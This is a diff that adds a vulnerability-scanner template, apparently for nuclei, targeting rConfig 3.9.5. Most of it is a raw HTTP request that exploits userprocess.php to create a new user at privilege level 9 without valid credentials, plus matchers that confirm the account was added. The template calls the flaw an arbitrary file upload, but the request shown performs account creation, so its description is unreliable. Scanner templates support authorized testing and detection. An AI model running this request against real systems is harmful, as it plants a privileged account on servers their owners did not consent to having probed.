@@ -1,0 +1,95 @@
+id: rconfig-file-upload
+name: rConfig 3.9.5 - Arbitrary File Upload
+author: dwisiswant0
+severity: high
+description: rConfig 3.9.5 is susceptible to an arbitrary file upload via the userprocess.php endpoint. An attacker can execute malware, obtain sensitive information, modify data, and/or gain full control over a compromised system without entering necessary credentials.
+tags:
+- rconfig
+- rce
+- edb
+- file-upload
+- instrusive
+- intrusive
+- vuln
+- nuclei
+references:
+- https://www.rconfig.com/downloads/rconfig-3.9.5.zip
+- https://www.exploit-db.com/exploits/48878
+info:
+  cwe-id: CWE-434
+  cvss-score: 8.8
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H
+  imported-from: nuclei
+variables:
+  randstr: jS0JUMvEU87PucAY
+requests:
+- raw:
+  - 'POST /lib/crud/userprocess.php HTTP/1.1
+
+    Host: {{Host}}
+
+    Accept: */*
+
+    Content-Type: multipart/form-data; boundary=01b28e152ee044338224bf647275f8eb
+
+    Cookie: PHPSESSID=jS0JUMvEU87PucAY
+
+
+    --01b28e152ee044338224bf647275f8eb
+
+    Content-Disposition: form-data; name="username"
+
+
+    jS0JUMvEU87PucAY
+
+    --01b28e152ee044338224bf647275f8eb
+
+    Content-Disposition: form-data; name="passconf"
+
+
+    Testing1@
+
+    --01b28e152ee044338224bf647275f8eb
+
+    Content-Disposition: form-data; name="password"
+
+
+    Testing1@
+
+    --01b28e152ee044338224bf647275f8eb
+
+    Content-Disposition: form-data; name="email"
+
+
+    test@jS0JUMvEU87PucAY.tld
+
+    --01b28e152ee044338224bf647275f8eb
+
+    Content-Disposition: form-data; name="editid"
+
+
+
+    --01b28e152ee044338224bf647275f8eb
+
+    Content-Disposition: form-data; name="add"
+
+
+    add
+
+    --01b28e152ee044338224bf647275f8eb
+
+    Content-Disposition: form-data; name="ulevelid"
+
+
+    9
+
+    --01b28e152ee044338224bf647275f8eb--'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - User jS0JUMvEU87PucAY successfully added to Database
+  - type: status
+    status:
+    - 302
